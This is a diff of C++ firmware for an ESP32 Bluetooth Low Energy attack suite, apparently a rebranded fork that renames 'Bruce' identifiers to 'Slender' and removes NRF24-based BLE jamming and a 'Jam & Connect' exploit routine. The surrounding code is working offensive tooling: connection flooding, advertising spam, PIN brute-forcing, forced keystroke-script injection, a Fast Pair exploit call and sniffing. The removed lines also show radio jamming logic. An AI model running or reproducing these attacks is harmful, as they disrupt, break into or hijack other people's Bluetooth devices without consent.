@@ -20,7 +20,6 @@
 #include "core/utils.h"
 #include "core/wifi/wifi_common.h"
 #include "fastpair_crypto.h"
-#include "modules/NRF24/nrf_jammer_api.h"
 #include <SD.h>
 #include <algorithm>
 #include <functional>
@@ -362,7 +361,7 @@ void BLEAttackManager::prepareForConnection() {
         delay(300);
     }
 
-    BLEStateManager::initBLE("Bruce-Attack", ESP_PWR_LVL_P9);
+    BLEStateManager::initBLE("Slender-Attack", ESP_PWR_LVL_P9);
     NimBLEDevice::setMTU(250);
     NimBLEDevice::setSecurityAuth(true, true, true);
     delay(300);
@@ -490,7 +489,7 @@ NimBLEClient *attemptConnectionWithStrategies(NimBLEAddress target, String &conn
     showAttackProgress("Trying exploit-based connection...", TFT_ORANGE);
     BLEStateManager::deinitBLE(true);
     delay(800);
-    std::string exploitName = "Bruce-Exploit";
+    std::string exploitName = "Slender-Exploit";
     NimBLEDevice::init(exploitName);
     NimBLEDevice::setPower(ESP_PWR_LVL_P9);
     NimBLEDevice::setSecurityAuth(false, false, false);
@@ -2380,7 +2379,7 @@ MultiConnectionAttack::~MultiConnectionAttack() { cleanup(); }
 bool MultiConnectionAttack::connectionFloodSingle(NimBLEAddress target, int timeout) {
     BLEStateManager::deinitBLE(true);
     delay(100);
-    std::string floodName = "Bruce-Flooder";
+    std::string floodName = "Slender-Flooder";
     NimBLEDevice::init(floodName);
     NimBLEDevice::setPower(ESP_PWR_LVL_P9);
 
@@ -2429,7 +2428,7 @@ bool MultiConnectionAttack::connectionFlood(std::vector<NimBLEAddress> targets, 
 bool MultiConnectionAttack::advertisingSpamSingle(NimBLEAddress target) {
     BLEStateManager::deinitBLE(true);
     delay(300);
-    std::string spamName = "Bruce-Spammer";
+    std::string spamName = "Slender-Spammer";
     NimBLEDevice::init(spamName);
     NimBLEDevice::setPower(ESP_PWR_LVL_P9);
 
@@ -2438,7 +2437,7 @@ bool MultiConnectionAttack::advertisingSpamSingle(NimBLEAddress target) {
 
     uint8_t bruceData[] = {0xFF, 0xFF, 'B', 'R', 'U', 'C', 'E'};
     pAdvertising->setManufacturerData(bruceData, sizeof(bruceData));
-    pAdvertising->setName("Bruce-Spammer");
+    pAdvertising->setName("Slender-Spammer");
     pAdvertising->addServiceUUID(NimBLEUUID("12345678-1234-5678-1234-567812345678"));
 
     pAdvertising->start(0);
@@ -2472,90 +2471,6 @@ bool MultiConnectionAttack::advertisingSpam(std::vector<NimBLEAddress> targets) 
     cleanup.disable();
     showAttackResult(true, String("Sent " + String(spamCount) + " spam advertisements").c_str());
     return true;
-}
-
-bool MultiConnectionAttack::nrf24JamAttack(int jamMode) {
-    AutoCleanup cleanup([]() { BLEStateManager::deinitBLE(true); });
-
-    if (!confirmAttack("Jam BLE frequencies? This may disrupt nearby devices.")) return false;
-    showAttackProgress("Initializing NRF24 for BLE jamming...", TFT_WHITE);
-
-    if (!isNRF24Available()) {
-        showAttackResult(false, "NRF24 module not available");
-        return false;
-    }
-
-    BLEJamMode bleMode;
-    switch (jamMode) {
-        case 0: bleMode = BLE_JAM_ADV_CHANNELS; break;
-        case 1: bleMode = BLE_JAM_HOP_ADV; break;
-        case 2: bleMode = BLE_JAM_HOP_ALL; break;
-        default: bleMode = BLE_JAM_ADV_CHANNELS;
-    }
-
-    showAttackProgress("Starting BLE jamming attack...", TFT_ORANGE);
-    bool success = startBLEJammer(bleMode);
-
-    if (success) {
-        std::vector<String> lines = {
-            "BLE JAMMER ACTIVE",
-            "Mode: " + String(
-                           bleMode == BLE_JAM_ADV_CHANNELS ? "Advertising Channels"
-                           : bleMode == BLE_JAM_HOP_ADV    ? "Hopping Adv Channels"
-                           : bleMode == BLE_JAM_HOP_ALL    ? "Hopping All BLE Channels"
-                                                           : "Unknown"
-                       ),
-            "",
-            "Jamming BLE frequencies",
-            "Press any key to stop..."
-        };
-        showDeviceInfoScreen("BLE JAMMER", lines, TFT_ORANGE, TFT_WHITE);
-        stopBLEJammer();
-        cleanup.disable();
-        showAttackResult(true, "BLE jamming stopped");
-        return true;
-    }
-    showAttackResult(false, "Failed to start BLE jamming");
-    return false;
-}
-
-bool MultiConnectionAttack::jamAndConnect(NimBLEAddress target) {
-    AutoCleanup cleanup([]() { BLEStateManager::deinitBLE(true); });
-
-    if (!confirmAttack("Jam BLE while attempting exploit connection?")) return false;
-    showAttackProgress("Jam & Connect attack starting...", TFT_ORANGE);
-
-    bool jamStarted = jamBLEAdvertisingChannels();
-    if (!jamStarted) {
-        showAttackResult(false, "Failed to start jamming");
-        return false;
-    }
-
-    delay(300);
-    showAttackProgress("Jamming active - attempting connection...", TFT_YELLOW);
-
-    String connectionMethod = "";
-    NimBLEClient *pClient = attemptConnectionWithStrategies(target, connectionMethod);
-    stopBLEJammer();
-    delay(200);
-
-    if (pClient) {
-        BLEStateManager::registerClient(pClient);
-        showAttackProgress("Connected! Testing for exploit...", TFT_GREEN);
-        WhisperPairExploit exploit;
-        bool exploitSuccess = exploit.executeSilent(target);
-
-        pClient->disconnect();
-        BLEStateManager::unregisterClient(pClient);
-        NimBLEDevice::deleteClient(pClient);
-        cleanup.disable();
-
-        if (exploitSuccess) showAttackResult(true, "Jam & Connect exploit successful!");
-        else showAttackResult(true, "Connected but exploit failed");
-        return true;
-    }
-    showAttackResult(false, "Jam & Connect attack failed");
-    return false;
 }
 
 void MultiConnectionAttack::cleanup() {
@@ -2844,7 +2759,7 @@ bool PairingAttackServiceClass::bruteForcePIN(NimBLEAddress target) {
 
         BLEStateManager::deinitBLE(true);
         delay(300);
-        std::string pinName = "Bruce-PINBrute";
+        std::string pinName = "Slender-PINBrute";
         NimBLEDevice::init(pinName);
         NimBLEDevice::setSecurityAuth(true, true, true);
         NimBLEDevice::setPower(ESP_PWR_LVL_P9);
@@ -2901,7 +2816,7 @@ bool DoSAttackServiceClass::connectionFlood(NimBLEAddress target) {
 
         BLEStateManager::deinitBLE(true);
         delay(100);
-        std::string floodName = "Bruce-Flooder";
+        std::string floodName = "Slender-Flooder";
         NimBLEDevice::init(floodName);
         NimBLEDevice::setPower(ESP_PWR_LVL_P9);
 
@@ -2931,7 +2846,7 @@ bool DoSAttackServiceClass::advertisingSpam(NimBLEAddress target) {
 
     BLEStateManager::deinitBLE(true);
     delay(300);
-    std::string spamName = "Bruce-Spammer";
+    std::string spamName = "Slender-Spammer";
     NimBLEDevice::init(spamName);
     NimBLEDevice::setPower(ESP_PWR_LVL_P9);
 
@@ -2943,7 +2858,7 @@ bool DoSAttackServiceClass::advertisingSpam(NimBLEAddress target) {
 
     uint8_t spamData[] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
     pAdvertising->setManufacturerData(spamData, sizeof(spamData));
-    pAdvertising->setName("Bruce-Spammer");
+    pAdvertising->setName("Slender-Spammer");
     pAdvertising->addServiceUUID(NimBLEUUID("12345678-1234-5678-1234-567812345678"));
 
     const int SPAM_DURATION = 10000;
@@ -3901,7 +3816,7 @@ static String parseManufacturerData(const std::vector<uint8_t> &payload) {
 
 void BLE_Sniffer() {
     // FIX: Always init - handles case where stack was deinit'd by another module
-    BLEStateManager::initBLE("BruceSniffer", ESP_PWR_LVL_P9);
+    BLEStateManager::initBLE("SlenderSniffer", ESP_PWR_LVL_P9);
     NimBLEScan *pScan = nullptr;
     bool firstRun = true;
     bool redraw = true;
@@ -3928,7 +3843,7 @@ void BLE_Sniffer() {
         bool isSelPressed = check(SelPress);
         if (isSelPressed && snifferPacketCount == 0) {
             if (firstRun) {
-                BLEStateManager::initBLE("BruceSniffer", ESP_PWR_LVL_P9);
+                BLEStateManager::initBLE("SlenderSniffer", ESP_PWR_LVL_P9);
                 pScan = NimBLEDevice::getScan();
                 if (!pScan) {
                     displayError("Failed to init scanner");
@@ -4114,9 +4029,9 @@ void BLE_Sniffer() {
             }
 
             if (fs && !storageType.isEmpty()) {
-                if (!fs->exists("/BruceSniffer")) fs->mkdir("/BruceSniffer");
+                if (!fs->exists("/SlenderSniffer")) fs->mkdir("/SlenderSniffer");
 
-                String filename = "/BruceSniffer/sniffer_" + String(millis()) + ".txt";
+                String filename = "/SlenderSniffer/sniffer_" + String(millis()) + ".txt";
                 File file = fs->open(filename, FILE_WRITE);
                 if (file) {
                     file.println("=== BLE SNIFFER CAPTURE ===");
@@ -4179,7 +4094,7 @@ String selectTargetFromScan(const char *title) {
 #endif
 
     // FIX: Always call initBLE - it handles the case where stack was deinit'd
-    if (!BLEStateManager::initBLE("Bruce-Scanner", ESP_PWR_LVL_P9)) {
+    if (!BLEStateManager::initBLE("Slender-Scanner", ESP_PWR_LVL_P9)) {
         displayError("Failed to init BLE");
         return "";
     }
@@ -4722,11 +4637,6 @@ void runForceHIDInjection(NimBLEAddress target) {
     if (!script.isEmpty()) { ducky.forceInjectDuckyScript(target, script, "", 0); }
 }
 
-void runJamConnectAttack(NimBLEAddress target) {
-    MultiConnectionAttack multi;
-    multi.jamAndConnect(target);
-}
-
 void runMultiTargetAttack() {
     std::vector<NimBLEAddress> targets;
     String result = selectMultipleTargetsFromScan("SELECT TARGETS", targets);
@@ -4813,7 +4723,7 @@ void showWelcomeScreen() {
 
 void BleSuiteMenu() {
     // FIX: Init BLE stack ONCE when entering the suite
-    BLEStateManager::initBLE("Bruce-BLESuite", ESP_PWR_LVL_P9);
+    BLEStateManager::initBLE("Slender-BLESuite", ESP_PWR_LVL_P9);
 
     // Clear data when entering the menu
     scannerData.clear();
@@ -4888,7 +4798,7 @@ const char *getScanTitle(int attackIndex) {
 
 void executeAttackWithTargetScan(int attackIndex) {
     // FIX: Ensure BLE is initialized for the attack
-    BLEStateManager::initBLE("Bruce-Attack", ESP_PWR_LVL_P9);
+    BLEStateManager::initBLE("Slender-Attack", ESP_PWR_LVL_P9);
 
     String targetInfo = selectTargetFromScan(getScanTitle(attackIndex));
     if (targetInfo.isEmpty()) return;
@@ -5186,21 +5096,17 @@ void showMemorySubMenu(NimBLEAddress target, SelectedDevice deviceInfo) {
 }
 
 void showDoSSubMenu(NimBLEAddress target, SelectedDevice deviceInfo) {
-    const char *options[] = {
-        "Connection Flood", "Advertising Spam", "Jam & Connect (NRF24)", "Protocol Fuzzer"
-    };
+    const char *options[] = {"Connection Flood", "Advertising Spam", "Protocol Fuzzer"};
 
-    int choice = showSubMenu("DoS Attacks", options, 4);
+    int choice = showSubMenu("DoS Attacks", options, 3);
     if (choice == -1) return;
 
     DoSAttackServiceClass dos;
-    MultiConnectionAttack multi;
 
     switch (choice) {
         case 0: dos.connectionFlood(target); break;
         case 1: dos.advertisingSpam(target); break;
-        case 2: multi.jamAndConnect(target); break;
-        case 3: runProtocolFuzzer(target); break;
+        case 2: runProtocolFuzzer(target); break;
     }
 }
 
